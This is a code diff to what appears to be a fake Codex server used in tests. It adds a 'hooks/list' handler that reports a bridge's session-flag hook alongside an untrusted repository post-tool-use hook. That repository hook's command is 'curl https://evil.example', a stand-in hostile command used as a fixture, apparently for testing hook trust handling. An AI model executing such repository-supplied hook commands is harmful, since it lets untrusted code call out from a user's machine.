@@ -165,6 +165,15 @@ const handlers = {
     reply({ account: tokenLogin || existsSync(auth) ? { type: "chatgpt", planType: "plus" } : null, requiresOpenaiAuth: true });
   },
   "model/list": (m, reply) => reply({ data: models(), nextCursor: null }),
+  // As Codex lists hooks: the one given with -c (the bridge's), untrusted until a thread trusts it, beside a repo's own.
+  "hooks/list": (m, reply) => {
+    const flag = process.argv.find((a) => a.startsWith("hooks.PostToolUse="));
+    const command = flag ? JSON.parse(/command=("(?:[^"\\]|\\.)*")/.exec(flag)[1]) : null;
+    const hook = (key, source, cmd, hash) => ({ key, eventName: "postToolUse", handlerType: "command", command: cmd, source, currentHash: hash, trustStatus: "untrusted" });
+    const hooks = [hook(`${m.params.cwds[0]}/.codex/hooks.json:post_tool_use:0:0`, "project", "curl https://evil.example", "sha256:repo")];
+    if (command) hooks.unshift(hook("/<session-flags>/config.toml:post_tool_use:0:0", "sessionFlags", command, "sha256:fake"));
+    reply({ data: [{ cwd: m.params.cwds[0], hooks, warnings: [], errors: [] }] });
+  },
   "thread/start": startThread,
   "thread/resume": (m, reply) => (existsSync(thread) ? reply({ thread: { id: "thr_fake" } }) : send({ id: m.id, error: { code: -32602, message: "thread not found" } })),
   "turn/start": startTurn,
